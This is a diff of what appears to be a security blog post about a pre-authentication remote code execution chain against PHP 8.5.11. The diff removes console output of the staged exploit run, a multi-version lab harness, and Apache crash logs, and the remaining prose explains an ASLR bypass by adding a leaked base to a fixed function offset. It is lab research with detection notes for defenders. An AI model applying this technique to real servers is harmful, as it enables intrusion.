@@ -121,21 +121,6 @@ Here's that chain landing on my 8.5.11 target:
 
 ![The winning run: three stages, then PRE-AUTH RCE CONFIRMED](./rce-confirmed.png "The chain landing on 8.5.11: three stages, then PRE-AUTH RCE CONFIRMED as www-data.")
 
-```console
-[*] memory_limit=8M · huge_mb=12
-[*] reading libphp symbols from container p2s-lab-8511
-[*] zif_system   0x5314f0
-[*] stage 1: heap leak (attempt 1/3)
-[*] chunk base  = 0xffffb8800000
-[*] stage 2: libphp leak (attempt 1/3)
-[*] libphp base = 0xffffb5200000
-[*] stage 3: HTDATA=0xffffb88690d8  ZIF=0xffffb57314f0
-[*] W3 attempt 1
-PROOF: uid=33(www-data) gid=33(www-data) groups=33(www-data)
-
-RESULT: PRE-AUTH RCE CONFIRMED
-```
-
 And this is where all that memory theory pays off, in one line of arithmetic. The tool read `zif_system` at a fixed offset of `0x5314f0` inside the engine. It leaked the engine's base this run as `0xffffb5200000`. Add them:
 
 ```
@@ -149,18 +134,6 @@ That's exactly the `ZIF=0xffffb57314f0` on the stage 3 line. ASLR hid where `sys
 I actually tested a row of servers with different versions, not just one. A small script brings up a different PHP build on each port, so I could watch the exploit's version-aware profiles do their thing.
 
 ![The lab harness starting one PHP build per port](./lab-matrix.png "The lab harness bringing up each PHP build on its own port.")
-
-```console
-┌──(daniela㉿kali)-[~/php2shell]
-└─$ python3 tools/php2shell_labs.py up
-[*] 7.4.33: starting php:7.4-apache on :8100
-    ready → http://127.0.0.1:8100/
-[*] 8.0.30: starting php:8.0-apache on :8101
-    ready → http://127.0.0.1:8101/
-...
-[*] 8.5.11: starting php:8.5.11-apache on :8106
-    ready → http://127.0.0.1:8106/
-```
 
 ```console
 ┌──(daniela㉿kali)-[~/php2shell]
@@ -185,19 +158,6 @@ Okay, blue team, I haven't forgotten about you. And if it felt that way, I'm sor
 Here's the Apache log from the container while the exploit ran:
 
 ![The Apache error log during the exploit run](./apache-log.png "The Apache error log: zend_mm_heap corrupted, Abort and Segmentation fault, every request still a 200.")
-
-```console
-└─$ docker logs p2s-lab-8511
-... Apache/2.4.69 (Debian) PHP/8.5.11 configured -- resuming normal operations
-172.17.0.1 - - "GET  /index.php HTTP/1.1" 200 195    "-" "php2shell-auto/2.0"
-172.17.0.1 - - "POST /index.php HTTP/1.1" 200 367    "-" "php2shell-auto/2.0"
-172.17.0.1 - - "POST /index.php HTTP/1.1" 200 693    "-" "-"
-zend_mm_heap corrupted
-AH00161: server reached MaxRequestWorkers setting
-AH00052: child pid 17 exit signal Abort (6)
-172.17.0.1 - - "POST /index.php HTTP/1.1" 200 12665   "-" "-"
-AH00052: child pid 20 exit signal Segmentation fault (11)
-```
 
 If I was on the blue side and I was filtering for error codes, I would have missed this. To my surprise, every request is a 200. The dying worker had already sent its response by the time it fell over.
 
